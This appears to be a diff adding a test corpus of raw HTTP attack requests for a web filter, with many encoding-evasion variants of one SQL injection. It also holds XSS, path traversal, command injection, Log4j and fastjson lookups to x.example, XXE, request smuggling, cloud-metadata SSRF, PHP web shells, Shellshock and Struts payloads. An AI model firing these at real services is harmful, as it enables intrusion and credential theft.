@@ -1,0 +1,255 @@
+### SQL in an address
+GET /items?id=1%27%20UNION%20SELECT%20password%20FROM%20users--%20-
+
+### A script in an address
+GET /search?q=%3Cscript%3Ealert%28document.cookie%29%3C%2Fscript%3E
+
+### A file of the system
+GET /show?file=../../../../etc/passwd
+
+### A command
+GET /ping?host=127.0.0.1%3Bcat%20/etc/passwd
+
+### Log4j
+GET /
+X-Api-Version: ${jndi:ldap://x.example/a}
+
+### SQL in JSON
+POST /api/items
+Content-Type: application/json
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON with PUT
+PUT /api/items
+Content-Type: application/json
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON under text/plain
+POST /api/items
+Content-Type: text/plain;charset=UTF-8
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON under octet-stream
+POST /api/items
+Content-Type: application/octet-stream
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON under an unknown type
+POST /api/items
+Content-Type: application/x-anything
+
+ {"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON without a type
+POST /api/items
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON under a form
+POST /api/items
+Content-Type: application/x-www-form-urlencoded
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in lines of JSON
+POST /api/items
+Content-Type: application/x-ndjson
+
+{"a":1}
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in a form under text/plain
+POST /api/items
+Content-Type: text/plain
+
+id=1%27%20UNION%20SELECT%20password%20FROM%20users--%20-
+
+### An external entity in XML
+POST /service
+Content-Type: application/xml
+
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
+
+### An external entity in XML under text/plain
+POST /service
+Content-Type: text/plain
+
+<?xml version="1.0"?><!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
+
+### SQL in packed JSON
+POST /api/items
+Content-Type: application/json
+Content-Encoding: gzip
+
+hex 1f8b08005ac7356b02ffab56ca4c51b25232545708f5f3f4f7530876f571750e5128482c2e2ecf2f4a51700bf2f755282d4e2d2ad6d555d055aa05005bc79ce030000000
+
+### Next.js: the way around the middleware
+GET /admin
+X-Middleware-Subrequest: middleware:middleware:middleware:middleware:middleware
+
+### httpoxy
+GET /
+Proxy: http://evil.example:8080
+
+### TRACE
+TRACE /
+
+### CONNECT
+CONNECT evil.example:443
+
+### An environment file
+GET /.env
+
+### The store of git
+GET /.git/config
+
+### A backup
+GET /index.php.bak
+
+### A dump of the machine
+GET /../../etc/shadow
+
+### A request within a request
+POST /
+Content-Length: 5
+Transfer-Encoding: chunked
+
+0
+
+### An own machine behind it
+GET /fetch?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F
+
+### A scanner
+GET /
+User-Agent: sqlmap/1.9
+
+### PHP in an upload
+POST /upload
+Content-Type: multipart/form-data; boundary=xx
+
+--xx
+Content-Disposition: form-data; name="file"; filename="a.php"
+Content-Type: image/png
+
+<?php system($_GET['c']); ?>
+--xx--
+
+### Shellshock
+GET /cgi-bin/a
+User-Agent: () { :;}; /bin/bash -c "cat /etc/passwd"
+
+### Java objects
+POST /api
+Content-Type: application/json
+
+{"@type":"com.sun.rowset.JdbcRowSetImpl","dataSourceName":"ldap://x.example/a","x":"java.lang.Runtime.getRuntime().exec('id')"}
+
+### SQL in packed JSON under octet-stream
+POST /api/items
+Content-Type: application/octet-stream
+Content-Encoding: gzip
+
+hex 1f8b080042cb356b02ffab56ca4c51b25232545708f5f3f4f7530876f571750e5128482c2e2ecf2f4a51700bf2f755282d4e2d2ad6d555d055aa05005bc79ce030000000
+
+### SQL in JSON behind a second member of gzip
+POST /api/items
+Content-Type: application/octet-stream
+Content-Encoding: gzip
+
+hex 1f8b080042cb356b02ff53000045cf6ce9010000001f8b080042cb356b02ffab56ca4c51b25232545708f5f3f4f7530876f571750e5128482c2e2ecf2f4a51700bf2f755282d4e2d2ad6d555d055aa05005bc79ce030000000
+
+### SQL in JSON packed twice
+POST /api/items
+Content-Type: text/plain
+Content-Encoding: deflate, gzip
+
+hex 1f8b080042cb356b02ff013800c7ff789cab56ca4c51b25232545708f5f3f4f7530876f571750e5128482c2e2ecf2f4a51700bf2f755282d4e2d2ad6d555d055aa050053020e49cad8341b38000000
+
+### SQL in JSON that only says it is packed
+POST /api/items
+Content-Type: text/plain
+Content-Encoding: br
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+
+### SQL in JSON in UTF-16
+POST /api/items
+Content-Type: application/octet-stream
+
+hex 7b0022006900640022003a00220031002700200055004e0049004f004e002000530045004c004500430054002000700061007300730077006f00720064002000460052004f004d002000750073006500720073002d002d0020002d0022007d00
+
+### SQL in JSON with a broken letter
+POST /api/items
+Content-Type: text/plain
+
+hex 7b226964ff223a22312720554e494f4e2053454c4543542070617373776f72642046524f4d2075736572732d2d202d227d
+
+### SQL in looser JSON
+POST /api/items
+Content-Type: text/plain
+
+{id:'1\' UNION SELECT password FROM users-- -'}
+
+### SQL in a part of several
+POST /api/items
+Content-Type: multipart/mixed; boundary=xx
+
+--xx
+Content-Type: application/json
+
+{"id":"1' UNION SELECT password FROM users-- -"}
+--xx--
+
+### SQL in a field of an AI call that is no text
+POST /v1/chat/completions
+Content-Type: application/json
+
+{"model":"m","user":"1' UNION SELECT password FROM users-- -","messages":[]}
+
+### SQL at the address of an AI call, as a form, without a match
+POST /v1/messages
+Content-Type: application/x-www-form-urlencoded
+
+content=1%27%20UNION%20SELECT%20password%20FROM%20users--%20-
+
+### A login of MongoDB
+POST /login
+Content-Type: application/json
+
+{"username":{"$ne":null},"password":{"$ne":null}}
+
+### A program for MongoDB
+GET /api/items?filter=%7B%22%24where%22%3A%22sleep(9000)%22%7D
+
+### The method in a field
+POST /api/items
+X-HTTP-Method-Override: TRACE
+
+### Another method behind GET
+GET /api/items
+X-HTTP-Method-Override: DELETE
+
+### A dump
+GET /backup/shop_db.sql.gz
+
+### A key
+GET /server.key
+
+### The type of Struts
+POST /upload.action
+Content-Type: %{(#_='multipart/form-data').(#cmd='id')}
+
+x
+
+### PHP in a data address
+POST /api/items
+Content-Type: application/json
+
+{"file":"data:image/png;base64,PD9waHAgc3lzdGVtKCRfR0VUWzBdKTs/Pg=="}
+
+### An address of the cloud in redirect_uri
+GET /oauth2/authorize?redirect_uri=http%3A%2F%2F127.0.0.1%2F&redirect_uri=http%3A%2F%2F169.254.169.254%2Flatest%2F
